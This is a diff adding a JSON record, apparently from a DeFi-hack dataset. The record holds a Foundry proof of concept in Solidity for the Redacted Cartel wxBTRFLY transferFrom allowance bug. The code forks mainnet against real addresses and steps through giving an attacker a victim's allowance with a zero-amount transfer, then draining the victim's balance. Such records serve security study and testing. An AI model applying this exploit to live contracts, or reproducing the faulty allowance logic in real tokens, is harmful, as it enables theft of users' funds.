@@ -1,0 +1,22 @@
+{
+  "id": "defihack_20220301_redactedcart",
+  "slug": "redactedcartel_smartcontractvu",
+  "vuln_type": "Smart-Contract-Vulnerability",
+  "protocol_name": "RedactedCartel",
+  "attack_date": "2022-03-01",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "RedactedCartel - Smart-Contract-Vulnerability",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\n\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\n/*\nRedacted Cartel Custom Approval Logic Exploit PoC\n\nThe vulnerability would have allowed a malicious attacker to assign a user’s allowance to themselves, enabling the attacker to steal that user’s funds.\n\na faulty implementation of standard transferFrom() ERC-20 function in wxBTRFLY token.\n*/\ncontract RedactedCartelExploit is Test {\n    CheatCodes cheats = CheatCodes(0x7109709ECfa91a80626fF3989D68f67F5b1DD12D);\n    IRedactedCartelSafeERC20 wxBTRFLY = IRedactedCartelSafeERC20(0x186E55C0BebD2f69348d94C4A27556d93C5Bd36C);\n\n    address Alice = 0x9ee1873ba8383B1D4ac459aBd3c9C006Eaa8800A;\n    address AliceContract = 0x0f41d34B301E24E549b7445B3f620178bff331be;\n    address Bob = 0x78186702Bd66905845B469E3b76d4FD63F8722d4;\n    address owner = 0x20B92862dcb9976E0AA11fAE766343B7317aB349; //owner of wxBTRFLY token\n\n    function setUp() public {\n        cheats.createSelectFork(\"mainnet\", 13_908_185); //13908185\n\n        // cheat.label(address(Alice), \"Alice\");\n        // cheat.label(address(AliceContract), \"AliceContract\");\n        // cheat.label(address(Bob), \"Bob\");\n        // cheat.label(address(owner), \"wxBTRFLYOwner\");\n    }\n\n    function testExploit() public {\n        //quick hack to bypass the \"onlyAuthorisedOperators\" modifier\n        cheats.prank(owner);\n        wxBTRFLY.unFreezeToken();\n\n        console.log(\"Before the Exploit !\");\n        console.log(\"Alice wxBTRFLY Token Balance: \", wxBTRFLY.balanceOf(Alice));\n        console.log(\"Bob wxBTRFLY Token Balance: \", wxBTRFLY.balanceOf(Bob));\n        console.log(\"--------------------------------------------------\");\n\n        // Step 1: Alice approves an address to spend wxBTRFLY Token on her behalf\n        cheats.prank(Alice);\n        wxBTRFLY.approve(AliceContract, 89_011_248_549_237_373_700); // wxBTRFLY.balanceOf(Alice)\n        console.log(\"wxBTRFLY Allowance of Alice->AliceContract : \", wxBTRFLY.allowance(Alice, AliceContract));\n        console.log(\"wxBTRFLY Allowance of Alice->Bob(Before transferFrom): \", wxBTRFLY.allowance(Alice, Bob));\n\n        /*\n            Custom vulnerable transferFrom function of wxBTRFLY token\n\n             function transferFrom(address sender, address recipient, uint256 amount) public virtual override onlyAuthorisedOperators returns (bool) {\n                _transfer(sender, recipient, amount);\n                _approve(sender, msg.sender, allowance(sender, recipient ).sub(amount, \"ERC20: transfer amount exceeds allowance\"));\n                return true;\n            }\n        */\n\n        // Step 2: Bob calls wxBTRFLY.transferFrom(Alice, aliceContract, 0),\n        // No transfer happens, but due to the allowance bug, Bob gets an allowance for Alice’s money\n        cheats.prank(Bob);\n        //_approve(Alice, Bob, allowance(Alice, AliceContract ).sub(0)\n        wxBTRFLY.transferFrom(Alice, AliceContract, 0);\n        console.log(\"wxBTRFLY Allowance of Alice->Bob(After transferFrom): \", wxBTRFLY.allowance(Alice, Bob));\n\n        //post-hack\n        cheats.prank(Bob);\n        wxBTRFLY.transferFrom(Alice, Bob, 89_011_248_549_237_373_700); // wxBTRFLY.balanceOf(Alice)\n\n        console.log(\"--------------------------------------------------\");\n        console.log(\"After the Exploit !\");\n        console.log(\"Alice wxBTRFLY Token Balance: \", wxBTRFLY.balanceOf(Alice));\n        console.log(\"Bob wxBTRFLY Token Balance: \", wxBTRFLY.balanceOf(Bob));\n    }\n}",
+  "metadata": {
+    "source_repo": "DeFiHackLabs",
+    "sol_path": "src/test/2022-03/RedactedCartel_exp.sol",
+    "is_unlisted": true
+  }
+}
